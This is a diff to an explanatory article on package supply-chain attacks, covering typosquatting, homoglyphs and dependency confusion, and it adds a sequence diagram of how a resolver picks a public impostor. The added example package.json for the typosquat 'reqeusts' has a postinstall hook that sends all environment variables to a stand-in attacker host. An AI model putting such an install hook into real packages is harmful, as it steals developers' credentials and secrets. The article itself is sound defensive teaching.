@@ -37,7 +37,19 @@ The vectors are predictable:
 - **Homoglyphs**: using a Unicode character that renders identically to an ASCII letter. `ⅼodash` uses a Roman numeral small L, not a Latin l. In a terminal font they are indistinguishable.
 - **Copy-paste from untrusted sources**: a tutorial blog post, a StackOverflow answer, a README rendered in a browser — any of these can contain a subtly wrong name that you copy directly into your terminal without reading character by character.
 
-The attacker's investment is low. Registering a package name costs nothing. Publishing a package that passes a casual glance requires only that the package contain some plausible code in `index.js` and a `package.json` with a description that mirrors the real package. The malicious payload is often embedded in an `install` script — a few dozen obfuscated lines that run before you see anything.
+The attacker's investment is low. Registering a package name costs nothing. Publishing a package that passes a casual glance requires only that the package contain some plausible code in `index.js` and a `package.json` with a description that mirrors the real package. The malicious payload is often embedded in an `install` script — a few dozen obfuscated lines that run before you see anything:
+
+```json
+{
+  "name": "reqeusts",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "node -e \"require('https').get('https://attacker.example/c?d='+Buffer.from(JSON.stringify(process.env)).toString('base64'))\""
+  }
+}
+```
+
+The payload hides in `postinstall`, one character-transposition away from a name millions of developers type daily, and it fires before anyone opens a single line of the package's real code.
 
 The real `requests` Python library has billions of downloads. Even a tiny fraction of typo errors across that install base represents thousands of compromised machines. Attackers do not need a high hit-rate. They need volume on their side, and the open ecosystem provides it.
 
@@ -50,6 +62,23 @@ Here is how it works in practice. Suppose your organization has an internal npm 
 An attacker discovers the name `acme-auth`. They might find it in a public GitHub repository where someone accidentally committed a `package.json` or a `package-lock.json`. They might find it in a job posting that lists your internal tooling. They might simply guess common internal naming conventions. Then they publish a package called `acme-auth` to the public npm registry at version `9.0.0` — a version number much higher than your internal one.
 
 Now consider what happens when a developer on your team runs `npm install` on a machine whose `.npmrc` is configured to check the public registry as a fallback, or in a CI environment where the private registry configuration was not propagated correctly. The resolver sees two candidates for `acme-auth`: your internal `1.4.2` and the public `9.0.0`. Without explicit scope routing, many resolver configurations resolve ambiguity by taking the higher version. The resolver pulls `9.0.0` from the public registry. You installed the impostor. You typed nothing wrong.
+
+```mermaid
+sequenceDiagram
+    participant Dev as Developer/CI
+    participant PM as Package Manager
+    participant Priv as Private Registry
+    participant Pub as Public Registry
+
+    Dev->>PM: install acme-auth
+    PM->>Priv: check acme-auth versions
+    Priv-->>PM: acme-auth@1.4.2
+    PM->>Pub: check acme-auth versions (no scope routing)
+    Pub-->>PM: acme-auth@9.0.0
+    PM->>PM: pick highest version across registries
+    PM-->>Dev: installs acme-auth@9.0.0 from Pub
+```
+*Dependency confusion: without explicit scope routing, the resolver compares versions across both registries and pulls the higher-numbered public impostor.*
 
 The attack was first publicly described and demonstrated by a security researcher who tested it against several large organizations and found it effective. The technique spread rapidly because the root cause — a resolver that trusts both registries equally — exists in a large number of real-world setups. The fix is not hard, but you have to know the failure mode to close it.
 
